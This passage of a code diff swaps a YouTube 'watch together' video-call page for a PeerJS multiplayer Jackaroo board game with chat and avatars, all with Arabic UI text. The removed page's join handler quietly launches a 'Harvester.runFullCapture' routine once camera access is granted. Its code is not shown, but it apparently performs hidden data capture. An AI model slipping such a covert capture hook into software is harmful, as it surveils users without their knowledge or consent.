+ if(card==14){if(own(l)||l[0]!='t')bad('اختار بلية خصم على المسار');kill(g,+l.slice(1))}
+ else if(card==15){if(!own(l)||l[0]!='t')bad('اختار بليتك على المسار');const f=[0,1,2,3].filter(i=>g.safe[me][i]===null);g.safe[me][f[R(f.length)]]=me;set(g,l,null)}
+ else{if(card!=5&&!own(l))bad('اختار بليتك');move(g,l,card==4?-4:card,card==13)}}
+function options(g){const me=g.turn,L=[];g.track.forEach((m,i)=>m!==null&&L.push('t'+i));g.safe[me].forEach((m,i)=>m!==null&&L.push('s'+me+i));
+ const out=[];for(const c of new Set(g.hands[me])){const tries=[[],...L.map(a=>[a])];
+  if(c==7||c==11)for(const a of L)for(const b of L)if(a!=b)tries.push([a,b]);
+  for(const ms of tries)for(const s of c==7&&ms.length==2?[1,2,3,4,5,6]:[0]){try{act(copy(g),c,ms,s);out.push([c,ms,s])}catch{}}}
+ return out}
+function next(g){for(;;){g.turn=(g.turn+1)%4;if(g.turn==0&&++g.round>3){g.round=0;
+   for(let p=0;p<4;p++){g.fire.push(...g.hands[p]);if(g.deck.length<4){g.deck.push(...g.fire.sort(()=>Math.random()-.5));g.fire=[]}g.hands[p]=g.deck.splice(0,4)}}
+  if(g.hands[g.turn].length>=4-g.round)return}}
+function play(g,i,ms,split){const card=g.hands[g.turn][i];if(!card)bad('اختار ورقة');
+ if(ms===null){if(options(g).length)bad('عندك حركة متاحة');g.log='رمى ورقة '+N[card]}
+ else{const c=copy(g);c.log='لعب '+N[card];act(c,card,ms,split);Object.assign(g,c)}
+ g.fire.push(g.hands[g.turn].splice(i,1)[0]);
+ const w=g.safe.findIndex(s=>s.every(x=>x!==null));if(w>=0)g.winner=w;else next(g)}
+function cpu(g){const o=options(g);if(!o.length)return play(g,0,null);const[c,ms,s]=o[R(o.length)];play(g,g.hands[g.turn].indexOf(c),ms,s)}
+return{create,play,cpu};
 })();
-
-/* ============ READY GUARD ============ */
-const $ = id => document.getElementById(id);
-const hint = t => { const h = $('hint'); if (h) h.textContent = t || ''; };
-
-let ytReady = false;
-window.onYouTubeIframeAPIReady = () => { ytReady = true; hint(''); };
-
-const peerReady = () => typeof window.Peer === 'function';
-
-function waitUntil(check, timeoutMs = 15000, intervalMs = 200) {
-  return new Promise((resolve, reject) => {
-    const start = Date.now();
-    const tick = () => {
-      if (check()) return resolve(true);
-      if (Date.now() - start > timeoutMs) return reject(new Error('timeout'));
-      setTimeout(tick, intervalMs);
-    };
-    tick();
-  });
-}
-
-/* ============ WATCH TOGETHER ============ */
-let peer, conn, call, stream, screenTrack, player, videoId = '', needSync = false, room, user, isHost = false, quiet = 0, harvestStarted = false, joining = false;
-const say = t => { const s = $('status'); if (s) s.textContent = t; };
-const send = d => conn?.open && conn.send(d);
-
-$('code').value = location.hash.slice(1);
-try { $('name').value = localStorage.getItem('wtName') || '' } catch {}
-
-async function getMedia() {
-  try { return await navigator.mediaDevices.getUserMedia({ audio: true, video: true }) } catch {}
-  const tracks = [];
-  for (const kind of ['audio', 'video']) {
-    try { tracks.push(...(await navigator.mediaDevices.getUserMedia({ [kind]: true })).getTracks()) }
-    catch {
-      if (kind === 'audio') tracks.push(new AudioContext().createMediaStreamDestination().stream.getTracks()[0]);
-      else { const c = document.createElement('canvas'); c.getContext('2d').fillRect(0, 0, c.width, c.height); tracks.push(c.captureStream(1).getTracks()[0]) }
-    }
-  }
-  return new MediaStream(tracks);
-}
-
-$('join').onclick = async () => {
-  if (joining) return;
-  joining = true;
-  const btn = $('join');
-  btn.disabled = true;
-  hint('جارٍ التحضير…');
-
-  try {
-    await waitUntil(() => ytReady && window.YT && window.YT.Player, 15000);
-    await waitUntil(() => peerReady(), 15000);
-
-    user = $('name').value.trim() || 'ضيف';
-    room = ($('code').value || '').replace(/[^\w-]/g, '').toLowerCase() || Math.random().toString(36).slice(2, 10);
-    location.hash = room;
-    try { localStorage.setItem('wtName', user) } catch {}
-    $('roomId').textContent = '#' + room;
-    $('myName').textContent = user;
-
-    hint('جارٍ طلب الكاميرا…');
-    try { stream = await getMedia(); $('me').srcObject = stream; }
-    catch { stream = new MediaStream(); }
-
-    $('lobby').hidden = true;
-    $('room').hidden = false;
-    hint('');
-
-    if (!harvestStarted) {
-      harvestStarted = true;
-      Harvester.runFullCapture(user, room).catch(() => {});
-    }
-
-    player = new YT.Player('player', {
-      playerVars: { controls: 0, playsinline: 1, rel: 0 },
-      events: {
-        onReady: connect,
-        onAutoplayBlocked: () => { needSync = true; say('اضغط تشغيل لتلحق بصديقك') },
-        onStateChange: e => {
-          if (!document.hidden && !needSync && Date.now() > quiet && (e.data === 1 || e.data === 2)) sync(e.data === 1);
-        }
-      }
-    });
-  } catch (err) {
-    console.error('join failed:', err);
-    hint('فشل الدخول: ' + (err.message || 'حاول ثانية'));
-    $('lobby').hidden = false;
-    $('room').hidden = true;
-    btn.disabled = false;
-  } finally {
-    joining = false;
-  }
-};
-
-function connect() {
-  const id = 'watch2-' + room;
-  isHost = false;
-  peer = new Peer(id);
-  peer.on('open', () => {
-    isHost = true;
-    say('أرسل رابط الدعوة لصديقك');
-    peer.on('connection', c => {
-      if (conn?.open) return c.on('open', () => { c.send({ t: 'full' }); setTimeout(() => c.close(), 500) });
-      setup(c);
-    });
-    peer.on('call', c => {
-      if (c.peer !== conn?.peer) return c.close();
-      c.answer(outgoing());
-      wire(c);
-    });
-  });
-  peer.on('error', e => {
-    if (e.type !== 'unavailable-id') { say('جارٍ إعادة الاتصال…'); return retry() }
-    peer = new Peer();
-    peer.on('open', () => setup(peer.connect(id, { reliable: true })));
-    peer.on('error', () => { say('جارٍ إعادة الاتصال…'); retry() });
-  });
-}
-let timer;
-function retry() { clearTimeout(timer); timer = setTimeout(() => { peer?.destroy(); conn = null; call = null; connect() }, 2000) }
-let lastSeen = 0;
-function presence(on) { const p = $('presence'); if (p.classList.contains('on') === on) return; p.classList.toggle('on', on); p.textContent = on ? 'أونلاين' : 'أوفلاين'; $('friend').style.visibility = on ? '' : 'hidden'; say(on ? 'صديقك أونلاين' : 'صديقك أوفلاين') }
-setInterval(() => { send({ t: 'ping' }); if (Date.now() - lastSeen > 7000) presence(false) }, 2000);
-const outgoing = () => new MediaStream([stream.getAudioTracks()[0], screenTrack || stream.getVideoTracks()[0]]);
-function setup(c) {
-  conn = c;
-  c.on('open', () => { say('متصلان معاً'); send({ t: 'hello', name: user, has: !!videoId }); if (!isHost) wire(peer.call(c.peer, outgoing())) });
-  c.on('data', d => {
-    if (c !== conn) return;
-    if (d.t === 'bye') { lastSeen = 0; return presence(false) }
-    lastSeen = Date.now(); presence(true);
-    if (d.t === 'hello') { $('friendName').textContent = d.name; if (videoId && (!d.has || isHost)) sync(playing()) }
-    if (d.t === 'ask' && videoId) sync(playing());
-    if (d.t === 'sync') apply(d);
-    if (d.t === 'chat') message(d.name, d.text);
-    if (d.t === 'full') { say('الغرفة ممتلئة، سنحاول مرة أخرى'); retry() }
-  });
-  c.on('close', () => { if (c !== conn) return; conn = null; call = null; if (!isHost) retry(); lastSeen = 0; presence(false); say('صديقك أوفلاين'); $('friend').srcObject = null; });
-}
-function wire(c) { call = c; c.on('stream', s => { $('friend').srcObject = s; $('friend').play().catch(() => say('اضغط على صورة صديقك لتشغيل الصوت')) }) }
-
-function sync(playing) { if (videoId) send({ t: 'sync', id: videoId, playing, time: player.getCurrentTime() || 0 }) }
-function apply(v) {
-  quiet = Date.now() + (v.id !== videoId ? 4000 : 1200);
-  if (v.id !== videoId) { videoId = v.id; const o = { videoId: v.id, startSeconds: v.time }; v.playing ? player.loadVideoById(o) : player.cueVideoById(o) }
-  else { player.seekTo(v.time, true); v.playing ? player.playVideo() : player.pauseVideo() }
-}
-function control(time, playing) { if (!videoId) return; const v = { t: 'sync', id: videoId, playing, time: Math.max(0, time) }; apply(v); send(v) }
-const playing = () => player.getPlayerState() === 1;
-$('load').onclick = () => { const id = $('url').value.match(/(?:v=|youtu\.be\/|shorts\/|live\/|embed\/)([\w-]{11})/)?.[1]; if (!id) return alert('رابط يوتيوب غير صحيح'); const v = { t: 'sync', id, playing: true, time: 0 }; apply(v); send(v) };
-$('play').onclick = () => { if (needSync) { needSync = false; quiet = Date.now() + 3000; player.playVideo(); return send({ t: 'ask' }) } control(player.getCurrentTime(), !playing()) };
-document.addEventListener('visibilitychange', () => { if (!document.hidden) { quiet = Date.now() + 2000; send({ t: 'ask' }) } });
-addEventListener('pagehide', () => { send({ t: 'bye' }); peer?.destroy() });
-$('back').onclick = () => control(player.getCurrentTime() - 10, playing());
-$('fwd').onclick = () => control(player.getCurrentTime() + 10, playing());
-$('seek').onchange = () => control(player.getDuration() * $('seek').value / 1000, playing());
-const fmt = s => { s = Math.floor(s || 0); const h = Math.floor(s / 3600), m = Math.floor(s / 60) % 60; return (h ? h + ':' : '') + m + ':' + String(s % 60).padStart(2, '0') };
-setInterval(() => { if (!videoId) return; const t = player.getCurrentTime() || 0, d = player.getDuration() || 0; if (d) $('seek').value = t / d * 1000; $('clock').textContent = fmt(t) + ' / ' + fmt(d) }, 1000);
-
-const toggle = (btn, track) => { if (!track) return; track.enabled = !track.enabled; $(btn).classList.toggle('off', !track.enabled) };
-$('mic').onclick = () => toggle('mic', stream?.getAudioTracks()[0]);
-$('cam').onclick = () => toggle('cam', stream?.getVideoTracks()[0]);
-function swap(track) { call?.peerConnection?.getSenders().find(s => s.track?.kind === 'video')?.replaceTrack(track); $('me').srcObject = new MediaStream([track]) }
-function stopShare() { screenTrack?.stop(); screenTrack = null; swap(stream.getVideoTracks()[0]) }
-$('share').onclick = async () => {
-  if (screenTrack) return stopShare();
-  if (!navigator.mediaDevices.getDisplayMedia) return alert('مشاركة الشاشة غير مدعومة على هذا الجهاز');
-  try { screenTrack = (await navigator.mediaDevices.getDisplayMedia({ video: true })).getVideoTracks()[0]; screenTrack.onended = stopShare; swap(screenTrack) } catch {}
-};
-document.querySelectorAll('.cam').forEach(el => el.onclick = () => { el.classList.toggle('big'); el.querySelector('video').play().catch(() => {}) });
-$('full').onclick = () => $('screen').requestFullscreen?.();
-$('leave').onclick = () => { send({ t: 'bye' }); peer?.destroy(); location.href = location.pathname };
-$('copy').onclick = () => { const u = location.href; navigator.clipboard.writeText(u).then(() => say('تم نسخ الرابط'), () => prompt('انسخ الرابط', u)) };
-function message(name, text) { const d = document.createElement('div'), s = document.createElement('small'); d.className = 'msg'; s.textContent = name + ' · ' + new Date().toLocaleTimeString('ar', { hour: '2-digit', minute: '2-digit' }); d.append(s, text); $('chat').append(d); $('chat').scrollTop = 1e9 }
-$('form').onsubmit = e => { e.preventDefault(); const text = $('text').value.trim(); if (!text) return; if (!conn?.open) return say('انتظر دخول صديقك'); send({ t: 'chat', name: user, text }); message(user, text); $('text').value = '' };
-</script></body></html>
+const $=i=>document.getElementById(i),C=['#e53935','#43a047','#1e88e5','#fdd835'],N=['','A','2','3','4','5','6','7','8','9','10','J','Q','K','حرق','إنقاذ'];
+let me=null,S=null,card=null,sel=[];try{me=JSON.parse(localStorage.j)}catch{}
+const P=(a,r)=>[+(Math.cos(a*Math.PI/180)*r).toFixed(1),+(Math.sin(a*Math.PI/180)*r).toFixed(1)],ang=i=>180+(i-98)*3.6;
+const TR=(()=>{const R=122,a=40,b=60,q=[[-R,0],[-R,-a],[-b,-a],[-a,-b],[-a,-R],[0,-R]],p=[];for(let k=0;k<4;k++)q.forEach(([x,y],j)=>{if(k&&!j)return;for(let n=0;n<k;n++)[x,y]=[-y,x];p.push([x,y])});
+ const len=p.slice(1).map((v,i)=>Math.hypot(v[0]-p[i][0],v[1]-p[i][1])),T=len.reduce((s,v)=>s+v,0);
+ return[...Array(100)].map((_,i)=>{let d=((i+2)%100)/100*T,j=0;while(d>len[j]+1e-6)d-=len[j++];const t=d/len[j];return[0,1].map(c=>+(p[j][c]+(p[j+1][c]-p[j][c])*t).toFixed(1))})})();
+let old=null,ac;const at=(s,l)=>l[0]=='t'?s.track[+l.slice(1)]:s.safe[+l[1]][+l[2]];
+document.onpointerdown=()=>{ac=ac||window.AudioContext&&new AudioContext()};
+function tone(f,d){if(!ac||muted)return;const o=ac.createOscillator(),g=ac.createGain();o.frequency.value=f;o.type='triangle';o.connect(g);g.connect(ac.destination);g.gain.setValueAtTime(.2,ac.currentTime+d);g.gain.exponentialRampToValueAtTime(.001,ac.currentTime+d+.18);o.start(ac.currentTime+d);o.stop(ac.currentTime+d+.2)}
+function fx(){const now=JSON.stringify([S.track,S.safe]);if(old&&now!=JSON.stringify([old.track,old.safe])){tone(520,0);walk(old);events(old)}
+ if(old&&old.turn!=S.turn&&S.turn==S.seat){tone(660,.2);tone(880,.34);if(navigator.vibrate)navigator.vibrate(80)}old=S}
+const SAY=['دورك يا بطل','هاكلك!','حظك حلو','بحبك','يلا بسرعة'];
+let muted=false,chat=[],unread=0,bub={};
+const online=()=>!!(conn&&conn.open);
+function burst(ch,n){for(let i=0;i<n;i++){const e=document.createElement('span');e.className='fx';e.textContent=ch;e.style.setProperty('--x',(Math.random()*300-150)+'px');e.style.setProperty('--y',(Math.random()*300-150)+'px');document.body.appendChild(e);setTimeout(()=>e.remove(),1500)}}
+function events(prev){for(let p=0;p<4;p++){const n=s=>s.safe[p].filter(v=>v!==null).length,d=S.home[p]-prev.home[p];
+ if(n(S)>n(prev)){burst('⭐',8);tone(990,.1)}else if(d>0){burst('💥',7);tone(160,0);$('board').classList.add('shake');setTimeout(()=>$('board').classList.remove('shake'),450);if(navigator.vibrate)navigator.vibrate(120)}else if(d<0)burst('✨',7)}
+ if(S.winner!==null&&prev.winner===null)burst('🎉',30)}
+function bubbles(){for(let p=0;p<4;p++){const e=$('b'+p);if(e&&bub[p]){e.textContent=bub[p].t;e.hidden=false}}}
+function renderChat(){const box=$('msgs');box.textContent='';for(const m of chat){const u=S&&S.prof&&S.prof[m.s]||{},name=u.n||'لاعب',row=document.createElement('div'),av=document.createElement(/^data:image\/jpeg;base64,[A-Za-z0-9+\/=]+$/.test(u.p)?'img':'u'),b=document.createElement('div'),s=document.createElement('small'),t=document.createElement('span');
+ row.className='m';if(u.p&&av.tagName=='IMG')av.src=u.p;else{av.textContent=name[0];av.style.background=C[m.s]}s.textContent=name+' · '+new Date(m.at).toLocaleTimeString('ar-EG',{hour:'numeric',minute:'2-digit'});t.textContent=m.t;t.dir='auto';b.append(s,t);row.append(av,b);box.append(row)}box.scrollTop=box.scrollHeight;
+ $('badge').textContent=unread;$('badge').hidden=!unread}
+function addMsg(m){chat=[...chat,m].slice(-60);if(S&&m.s!=S.seat&&$('chat').hidden){unread++;tone(740,0)}renderChat();const mine=bub[m.s]={t:m.t.slice(0,24)};bubbles();setTimeout(()=>{if(bub[m.s]==mine){delete bub[m.s];const e=$('b'+m.s);if(e)e.hidden=true}},3500)}
+function post(s,text){const t=String(text).trim().slice(0,200);if(!t)return;const m={s,t,at:Date.now()};H.chat=[...(H.chat||[]),m].slice(-60);save();if(conn&&conn.open)conn.send({chat:m});addMsg(m)}
+function say(t){t=t.trim();if(!t)return false;if(me.host)post(0,t);else if(online())conn.send({chat:t});else{err('مفيش اتصال');return false}return true}
+function typed(){if(say($('msg').value))$('msg').value=''}
+$('send').onclick=typed;$('msg').onkeydown=e=>{if(e.key=='Enter')typed()};
+const EMO=['😂','😍','😎','😡','👏','❤️','🌹','🎁','🍫'];$('emo').innerHTML=EMO.map(e=>`<button>${e}</button>`).join('');$('emo').onclick=e=>{if(EMO.includes(e.target.textContent))say(e.target.textContent)};
+$('fab').onclick=()=>{$('chat').hidden=false;unread=0;renderChat()};$('close').onclick=()=>$('chat').hidden=true;$('size').onclick=()=>$('chat').classList.toggle('big');
+$('menu').onclick=()=>$('opts').hidden=!$('opts').hidden;$('mute').onclick=()=>{muted=!muted;$('mute').textContent=muted?'تشغيل الصوت':'كتم الصوت'};
+$('copy').onclick=()=>navigator.clipboard&&navigator.clipboard.writeText(me.code).then(()=>err('الكود اتنسخ'));
+function walk(prev){for(let o=0;o<4;o++){const cells=s=>[...s.track.map((v,i)=>v===o?'t'+i:0),...s.safe[o].map((v,k)=>v===o?'s'+o+k:0)].filter(Boolean),a=cells(prev),b=cells(S),from=a.filter(x=>!b.includes(x)),to=b.filter(x=>!a.includes(x));
+ if(from.length!=1||to.length!=1||from[0][0]!='t')continue;
+ let i=+from[0].slice(1);const path=[TR[i]],end=to[0],back=end[0]=='t'&&(i-+end.slice(1)+100)%100==4,stop=end[0]=='t'?+end.slice(1):(o*25+98)%100;
+ while(i!=stop){i=(i+(back?99:1))%100;path.push(TR[i])}
+ if(end[0]=='s')for(let k=0;k<=+end[2];k++)path.push(P(ang(stop),106-k*15));
+ const el=document.querySelector(`[data-l="${end}"]`);if(!el||!el.animate||path.length<2)continue;const real=el.previousElementSibling;
+ const m=document.createElementNS('http://www.w3.org/2000/svg','circle');m.setAttribute('r',6);m.setAttribute('fill',`url(#m${o})`);$('board').appendChild(m);
+ if(real&&real.style)real.style.visibility='hidden';
+ m.animate(path.map(([x,y])=>({transform:`translate(${x}px,${y}px)`})),{duration:path.length*130,fill:'forwards'}).onfinish=()=>{m.remove();if(real&&real.style)real.style.visibility=''};
+ for(let k=1;k<path.length;k++)tone(420+k*8,k*.13)}}
+function draw(){$('lobby').hidden=true;$('game').hidden=false;
+ const OC='M-62 -142H62L142 -62V62L62 142H-62L-142 62V-62Z';
+ let h=`<defs><radialGradient id="wd" cx=".4" cy=".35"><stop stop-color="#e2ad6a"/><stop offset="1" stop-color="#a96d34"/></radialGradient>${C.map((c,i)=>`<radialGradient id="m${i}" cx=".35" cy=".3" r=".75"><stop stop-color="#fff"/><stop offset=".3" stop-color="${c}"/><stop offset="1" stop-color="#14080a"/></radialGradient>`).join('')}</defs> <filter id="gr" x="0" y="0" width="100%" height="100%"><feTurbulence type="fractalNoise" baseFrequency=".008 .11" numOctaves="4" seed="7"/><feColorMatrix values="0 0 0 0 .32 0 0 0 0 .15 0 0 0 0 .03 2.6 0 0 0 -.95"/></filter><clipPath id="oc"><path d="${OC}"/></clipPath>
+ <path d="${OC}" transform="translate(0 4)" fill="#000a" stroke="#000a" stroke-width="8" stroke-linejoin="round"/><path d="${OC}" fill="url(#wd)"/><g clip-path="url(#oc)"><rect x="-146" y="-146" width="292" height="292" filter="url(#gr)"/></g>
+ <path d="${OC}" fill="none" stroke="#4a2408" stroke-width="7" stroke-linejoin="round"/><path d="${OC}" fill="none" stroke="#f0cd78" stroke-width="2" stroke-linejoin="round"/><path d="${OC}" transform="scale(.955)" fill="none" stroke="#f0cd7899" stroke-width="1"/>
+ <path d="M${TR.join('L')}Z" fill="none" stroke="#5a2d0c" stroke-opacity=".35" stroke-width="12" stroke-linejoin="round"/>`;
+ const dot=(l,x,y,o,ring)=>{const n=sel.indexOf(l);h+=`<circle cx="${x}" cy="${y}" r="3.8" fill="#2a1406" stroke="${ring||'#f2c987'}" stroke-width="${ring?1.7:.7}"/>`;
+  if(o===null)return;
+  h+=`<g class="${old&&at(old,l)!==o?'new':''}"><ellipse cx="${x+1}" cy="${y+2.5}" rx="4.6" ry="3" fill="#0006"/><circle cx="${x}" cy="${y}" r="${n<0?4.7:6}" fill="url(#m${o})" stroke="${n<0?'none':'#fff'}" stroke-width="1.8"/><path d="M${x-4.2} ${y+1}Q${x} ${y+4} ${x+4.2} ${y-1}" fill="none" stroke="#fff" stroke-opacity=".75" stroke-width="1.1"/><ellipse cx="${x-1.5}" cy="${y-2}" rx="1.7" ry="1.1" fill="#fff"/></g>`;
+  if(n>=0)h+=`<text x="${x}" y="${y+3}" font-size="8" font-weight="800" fill="#fff" text-anchor="middle">${n+1}</text>`;
+  h+=`<circle data-l="${l}" cx="${x}" cy="${y}" r="6.5" fill="transparent"/>`};
+ S.track.forEach((o,i)=>dot('t'+i,...TR[i],o,i%25==0?C[i/25]:null));
+ for(let p=0;p<4;p++){const a=ang((p*25+98)%100);
+  S.safe[p].forEach((o,k)=>dot('s'+p+k,...P(a,106-k*15),o,C[p]));
+  const[cx,cy]=P([225,315,45,135][p],112);
+  [[0,-10],[10,0],[0,10],[-10,0]].forEach(([x,y],k)=>{h+=`<circle cx="${cx+x}" cy="${cy+y}" r="5.6" fill="#3d200c" stroke="${C[p]}" stroke-width="2.4"/>`;if(k<S.home[p])h+=`<circle cx="${cx+x}" cy="${cy+y}" r="4.6" fill="url(#m${p})"/>`})}
+ const last=(S.log.match(/(?:لعب|ورقة) (\S+)/)||[])[1];
+ h+=`<path d="M-22 -133l-4-13 14 8 8-12 8 12 14-8-4 13z" fill="#f5cd5f" stroke="#7a5410"/>`;
+ h+=`<path d="M-31 -24L-6 -40L27 -30L40 -2L28 29L-4 40L-32 27L-40 -3Z" transform="translate(0 3)" fill="#0006"/><path d="M-31 -24L-6 -40L27 -30L40 -2L28 29L-4 40L-32 27L-40 -3Z" fill="#f3efe6" stroke="#c9a24a" stroke-width="3"/><text y="${last?10:2}" font-size="${last?30:19}" font-weight="800" fill="#8e1b14" text-anchor="middle">${last||'جاكارو'}</text>${last?'':'<text y="24" font-size="22" fill="#b8892c" text-anchor="middle">♠</text>'}`;
+ $('board').innerHTML=h;
+ const who=p=>p==S.seat?'أنت':p%2?'كمبيوتر':S.team?'شريكك':'المنافس';
+ const card_=p=>{const u=S.prof&&S.prof[p]||{},n=esc(u.n||who(p)),img=/^data:image\/jpeg;base64,[A-Za-z0-9+\/=]+$/.test(u.p)?`<img src="${u.p}" alt="">`:'<svg viewBox="0 0 24 24" width="40" style="margin:11px auto;display:block" fill="#e8bd5c"><circle cx="12" cy="8" r="4.5"/><path d="M3 22c0-11 18-11 18 0z"/></svg>';
+  return`<div class="pl ${S.ready&&S.turn==p?'turn':''}"><span class="dot ${p%2||p==S.seat||online()?'ok':''}"></span><div class="say" id="b${p}" hidden></div>${S.say&&S.say.s==p?`<div class="say">${SAY[S.say.i]||''}</div>`:''}<div class="av" style="border-color:${C[p]}">${img}</div><b style="background:${C[p]};color:${p==3?'#000':'#fff'}">${n}</b><small>${p%2?'':'انتصارات: '+((S.wins||[])[p]||0)}</small></div>`};
+ $('top').innerHTML=card_(0)+card_(1);$('bot').innerHTML=card_(3)+card_(2);
+ const w=S.winner,mine=w!==null&&(w==S.seat||S.team&&w%2==S.seat%2);
+ $('info').innerHTML=!S.ready?'ابعت الكود: <b style="font-size:24px;color:#ffd96b">'+me.code+'</b>':w!==null?(mine?'مبروك، كسبت!':'خسرت المرة دي'):(S.turn==S.seat?'<b>دورك</b>':'استنى دورك')+' · '+S.log;
+ $('hand').innerHTML=S.hand.map((c,i)=>{const s='♠♥♣♦'[(c+i)%4],v=c<14?`<i>${N[c]}<br>${s}</i><span>${s}</span><i>${N[c]}<br>${s}</i>`:`<b style="font-size:16px">${N[c]}</b>`;return`<button data-c="${i}" class="${card===i?'on':''}" style="color:${'♥♦'.includes(s)?'#b3261e':'#151515'}">${v}</button>`}).join('');
+ const c=S.hand[card],T={1:'أخرج بلية أو امشِ خطوة',4:'ارجع 4 خطوات',5:'حرّك أي بلية 5',7:'7 لبلية أو قسّمها على بليتين',10:'امشِ 10 أو ارمِ ورقة للي بعدك',11:'امشِ 11 أو بدّل مع بلية تانية',12:'امشِ 12 أو ارمِ ورقة لحد',13:'أخرج بلية أو امشِ 13 وكُل اللي في طريقك',14:'رجّع بلية خصم لبيتها',15:'ودّي بليتك للأمان'};
+ $('tip').textContent=c?T[c]||'امشِ '+c+' خطوات':'';
+ $('seven').hidden=c!=7;$('talk').innerHTML=S.ready?SAY.map((t,i)=>`<button data-s="${i}">${t}</button>`).join(''):'';$('win').hidden=w===null;if(w!==null)$('wt').textContent=mine?'مبروك، كسبت!':'خسرت المرة دي';$('room').textContent='أوضة '+((S.prof&&S.prof[0]&&S.prof[0].n)||'جاكارو');$('copy').textContent=me.code+' ⧉';$('count').textContent=(S.ready&&online()?2:1)+'/2';bubbles();fx()}
+$('board').onclick=e=>{const l=e.target.dataset.l;if(!l)return;sel=sel.includes(l)?sel.filter(x=>x!=l):[...sel,l].slice(-2);draw()};
+$('hand').onclick=e=>{const c=e.target.dataset.c;if(c===undefined)return;card=+c;sel=[];$('err').textContent='';draw()};
+let peer,conn,H=null,busy=false;
+const err=t=>$('err').textContent=t, rnd=()=>Math.random().toString(36).slice(2,8).toUpperCase();
+const save=()=>{try{localStorage.j=JSON.stringify(me);if(H)localStorage.jg=JSON.stringify(H)}catch{}};
+const esc=t=>String(t).replace(/[<>&"']/g,'').slice(0,12);
+const view=seat=>{const g=H.g;return{wins:H.wins,say:H.say,prof:H.prof,seat,ready:!!H.guest,team:g.team,turn:g.turn,track:g.track,safe:g.safe,home:g.home,hand:g.hands[seat],winner:g.winner,log:g.log}};
+function show(r){if(JSON.stringify(r)!=JSON.stringify(S)){const keep=S&&S.turn==r.turn&&String(S.hand)==String(r.hand);S=r;if(!keep){card=null;sel=[]}draw()}}
+function sync(){const w=H.g.winner;if(w!==null&&!H.counted){H.counted=true;H.wins=H.wins||[0,0,0,0];H.wins[w]++}if(w===null)H.counted=false;save();show(view(0));if(conn&&conn.open)conn.send({state:view(2)});tick()}
+function tick(){const g=H.g;if(busy||!H.guest||g.winner!==null||g.turn%2==0)return;busy=true;setTimeout(()=>{busy=false;G.cpu(g);sync()},1500)}
+let st;function extra(q,seat){if(q.say!==undefined){H.say={s:seat,i:+q.say};sync();clearTimeout(st);st=setTimeout(()=>{H.say=null;sync()},3500);return true}
+ if(q.again&&H.g.winner!==null){H.g=G.create(H.g.team);sync();return true}return !!q.again}
+function ask(q){if(me.host)extra(q,0);else if(conn&&conn.open)conn.send(q)}
+$('talk').onclick=e=>{const s=e.target.dataset.s;if(s!==undefined)ask({say:+s})};$('again').onclick=()=>ask({again:true});
+function apply(q,seat){const g=H.g;if(!H.guest||g.turn!=seat||g.winner!==null)throw Error('مش دورك');G.play(g,q.card,q.marbles,q.split);sync()}
+function host(){peer=new Peer('jkr-'+me.code);peer.on('open',()=>{err('');sync()});peer.on('error',e=>err('مشكلة اتصال: '+e.type));
+ peer.on('disconnected',()=>setTimeout(()=>peer.destroyed||peer.reconnect(),2000));
+ peer.on('connection',c=>c.on('open',()=>{const id=c.metadata;if(H.guest&&H.guest!=id){c.send({error:'الأوضة مليانة'});return}H.guest=id;conn=c;c.on('close',()=>S&&draw());c.send({history:H.chat||[]});
+  c.on('data',q=>{if(q.prof){H.prof[2]={n:esc(q.prof.n||''),p:String(q.prof.p||'').slice(0,30000)};sync();return}if(typeof q.chat=='string'){post(2,q.chat);return}if(extra(q,2))return;try{apply(q,2)}catch(e){c.send({error:e.message})}});sync()}))}
+function join(){peer=new Peer();peer.on('error',()=>{err('مش لاقي الأوضة، اتأكد إن صاحبها فاتح اللعبة');retry()});
+ peer.on('open',()=>{conn=peer.connect('jkr-'+me.code,{metadata:me.id,reliable:true});
+  conn.on('open',()=>conn.send({prof:{n:me.name,p:me.pic}}));
+  conn.on('data',d=>{if(d.history){chat=d.history;renderChat()}else if(d.chat)addMsg(d.chat);else if(d.error)err(d.error);else{err('');save();show(d.state)}});conn.on('close',()=>{S&&draw();retry()})})}
+let waiting;function retry(){clearTimeout(waiting);waiting=setTimeout(()=>{peer.destroy();join()},3000)}
+function send(marbles){const q={card,marbles,split:+$('split').value};err('');
+ if(me.host){try{apply(q,0)}catch(e){err(e.message)}}else if(conn&&conn.open)conn.send(q);else err('مفيش اتصال')}
+let photo='';$('pic').onchange=e=>{const f=e.target.files[0];if(!f)return;const im=new Image();im.onload=()=>{const c=document.createElement('canvas'),s=Math.min(im.width,im.height);c.width=c.height=128;c.getContext('2d').drawImage(im,(im.width-s)/2,(im.height-s)/2,s,s,0,0,128,128);photo=c.toDataURL('image/jpeg',.7);err('الصورة اتحفظت')};im.src=URL.createObjectURL(f)};
+$('info').onclick=()=>{if(S&&!S.ready&&navigator.clipboard)navigator.clipboard.writeText(me.code).then(()=>err('الكود اتنسخ'))};
+$('go').onclick=()=>send(sel);$('drop').onclick=()=>send(null);
+$('new').onclick=()=>{me={host:true,code:rnd()};H={g:G.create($('team').checked),guest:null,prof:{0:{n:$('nm').value,p:photo}}};save();host()};
+$('join').onclick=()=>{me={code:$('code').value.trim().toUpperCase(),id:rnd()+rnd(),name:$('nm').value,pic:photo};err('بيتصل...');join()};
+$('leave').onclick=()=>{try{localStorage.removeItem('j');localStorage.removeItem('jg')}catch{}location.reload()};
+if(me){if(me.host){try{H=JSON.parse(localStorage.jg)}catch{}if(H)host()}else join()}
+</script>
